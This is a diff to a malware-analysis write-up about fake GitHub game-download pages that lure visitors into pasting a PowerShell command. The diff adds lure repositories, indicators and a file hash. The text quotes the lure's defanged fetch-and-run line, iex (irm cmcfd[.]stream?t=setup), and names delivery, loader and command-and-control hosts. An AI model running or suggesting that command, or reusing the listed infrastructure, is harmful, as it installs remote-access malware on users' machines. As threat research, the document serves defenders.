@@ -20,7 +20,7 @@ The page looks like a game download, with the title, the cover picture and a lis
 "game";iex (irm cmcfd[.]stream?t=setup)
 ```
 
-The line fetches a script and runs it without showing its contents. The same box says the game will start from the desktop afterwards, yet there it names Animal Crossing New Horizons, so the text was probably reused from another page. A second GitHub page, under the name of a Pokémon game, pointed at the same host and was already gone when it was checked.
+The line fetches a script and runs it without showing its contents. The same box says the game will start from the desktop afterwards, yet there it names Animal Crossing New Horizons, so the text was probably reused from another page. A second GitHub page, under the name of a Pokémon game, pointed at the same host and was already gone when it was checked. On 2026-12-23 two more repositories had a README command that names this host.
 
 ## The attack
 
@@ -80,7 +80,7 @@ On 2026-12-11 the three host names used in this attack, `cmcfd[.]stream`, `sc[.]
 
 The indicator list also has a second group of hosts, which belongs to a different PowerShell script and not to the ScreenConnect installer. On 2026-12-11 `cmcfd[.]cfd`, which has nearly the same name as the delivery host, served that script. It ran in part in a sandbox and the rest was read, and it is written to download a password-protected archive and start the program inside. From the parts of that program that were read, without running it, I judge it to be a loader that takes orders from a server. The main server named in it, `moooooooooooops[.]cv`, was not contacted for this case.
 
-Six more hosts, `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd` and `nkrnl[.]cfd`, appear in public urlscan.io scans between 2026-10-18 and 2026-11-30, serving an archive at `/assets/2.zip` from `2.26.150[.]12`, the address that `cmcfd[.]cfd` also used. Their archives were not analysed, and requests to the hosts on 2026-12-12 got no file.
+Six more hosts, `gitrm[.]sbs`, `gitview[.]sbs`, `viewgit[.]sbs`, `gitsl[.]xyz`, `kernelscv[.]cfd` and `nkrnl[.]cfd`, appear in public urlscan.io scans between 2026-10-18 and 2026-11-30, serving an archive at `/assets/2.zip` from `2.26.150[.]12`, the address that `cmcfd[.]cfd` also used. Their archives were not analysed, and requests to the hosts on 2026-12-12 got no file. On 2026-12-23 four repositories, one of them a fork, had a README command that names `kernelscv[.]cfd` or `nkrnl[.]cfd`.
 
 Two next-stage hosts of the same group, `shcmd[.]cfd` and `csrwin[.]cfd`, used that address too. The first script of `shcmd[.]cfd` ran in a sandbox on 2026-12-21. It is 675 bytes long, has the SHA-256 `80404bc84994f772361ae12cc6344491080e43e3a89d5185d19174b808df81c1` and fetches a second script from the same host, and the page on the [encrypted PowerShell kit](../encrypted-powershell-kit/) describes what that script does.
 
@@ -141,17 +141,17 @@ The ScreenConnect scripts and the installer were downloaded from `cmcfd[.]stream
 
 ## Indicators
 
-You can find all 15 indicators for this case in [indicators.csv](indicators.csv).
+You can find all 21 indicators for this case in [indicators.csv](indicators.csv).
 
 | Role | Count |
 | --- | --- |
+| lure repository | 7 |
 | next-stage archive host | 6 |
 | next-stage host | 3 |
 | command-and-control host | 1 |
 | delivery host | 1 |
 | host with the same page | 1 |
 | installer download host | 1 |
-| lure repository | 1 |
 | remote-access server | 1 |
 
 ## Files
@@ -162,3 +162,4 @@ You can find all 15 indicators for this case in [indicators.csv](indicators.csv)
 | `b0bfdd4e4152c5a8ff46263e4fe3ef81bf4b1365471693fb53050e2d80e231c7` |
 | `a2a8d42b3f18418c394af1e777bc346d324841b0b6daa5580085877a49ce5ab2` |
 | `fe316d6dc918504afa5062c08a32dfd91a0518b3ef4b5d90d3f028810858addd` |
+| `80404bc84994f772361ae12cc6344491080e43e3a89d5185d19174b808df81c1` |
